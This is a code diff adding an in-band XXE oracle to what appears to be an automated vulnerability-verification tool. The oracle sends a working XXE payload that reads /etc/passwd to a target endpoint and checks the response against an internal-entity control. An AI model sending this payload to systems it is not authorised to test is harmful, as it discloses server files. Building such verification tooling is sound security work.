@@ -246,6 +246,81 @@ def run_cmdi_oracle(runner, hyp, reproductions: int = 2) -> OracleVerdict:
     )
 
 
+_XXE_PAYLOAD = '<?xml version="1.0"?><!DOCTYPE r [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><r>&xxe;</r>'
+_XXE_CONTROL = '<?xml version="1.0"?><!DOCTYPE r [<!ENTITY xxe "rampart-canary-value">]><r>&xxe;</r>'
+
+
+def run_xxe_oracle(runner, hyp, reproductions: int = 2) -> OracleVerdict:
+    """In-band XXE: the parsed external entity's file content comes back in the response.
+
+    The blind (out-of-band) path only works when the target can reach a collaborator and the
+    endpoint reflects nothing. An endpoint that echoes the parsed document leaks the file directly,
+    and that is provable without any listener: the payload declares an external entity pointing at
+    ``/etc/passwd`` and the response has to contain a real passwd root line. The same document with
+    an *internal* entity is the control — if the endpoint leaks passwd content regardless of what
+    the entity points at, the control leaks it too and nothing is confirmed. A reflected payload
+    cannot satisfy the signature either: the request body never contains ``root:...:0:0:``.
+    """
+    path = hyp["endpoint_path"]
+    hid = hyp.get("id")
+
+    def _post(body, rationale, summary):
+        return runner.post(
+            path,
+            body,
+            content_type="application/xml",
+            payload_class="boundary-probe",
+            rationale=rationale,
+            hypothesis_id=hid,
+            summary=summary,
+        )
+
+    probe = _post(_XXE_PAYLOAD, "XXE probe: external entity reads /etc/passwd in-band", "xxe probe")
+    control = _post(_XXE_CONTROL, "XXE negative control: internal entity only", "xxe control")
+    if not probe.executed or not control.executed:
+        return OracleVerdict(
+            False, "XXE", reasons=["probe blocked by policy"], evidence=_collect(probe, control)
+        )
+
+    disclosed = bool(_TRAVERSAL_SIGNATURE.search(probe.body or ""))
+    control_clean = not _TRAVERSAL_SIGNATURE.search(control.body or "")
+    reflected_payload = "file:///etc/passwd" in (probe.body or "")
+
+    reasons, fp = [], []
+    reasons.append(
+        ("PASS" if disclosed else "FAIL")
+        + ": the external entity's file content appears in the response (a real passwd root line)"
+    )
+    reasons.append(
+        ("PASS" if control_clean else "FAIL")
+        + ": the internal-entity control response does NOT contain file content"
+    )
+    fp.append(f"file content disclosed={disclosed}; control-leaks={not control_clean}")
+    fp.append(
+        "the signature is file content, not the payload text"
+        f" (payload reflected verbatim: {reflected_payload})"
+    )
+    decisive = disclosed and control_clean
+
+    repro_ok = 0
+    if decisive:
+        for i in range(reproductions):
+            r = _post(_XXE_PAYLOAD, f"reproduction #{i + 1} in-band XXE", f"xxe repro {i + 1}")
+            if r.executed and _TRAVERSAL_SIGNATURE.search(r.body or ""):
+                repro_ok += 1
+        fp.append(f"reproduced {repro_ok}/{reproductions} times from clean requests")
+
+    return OracleVerdict(
+        validated=decisive and repro_ok >= reproductions,
+        vuln_class="XXE",
+        reasons=reasons,
+        false_positive_checks=fp,
+        reproductions=repro_ok,
+        evidence=_collect(probe, control),
+        controls={"disclosed": disclosed, "control_clean": control_clean},
+    )
+
+
 def run_traversal_oracle(runner, hyp, reproductions: int = 2) -> OracleVerdict:
     return _marker_oracle(
         runner,
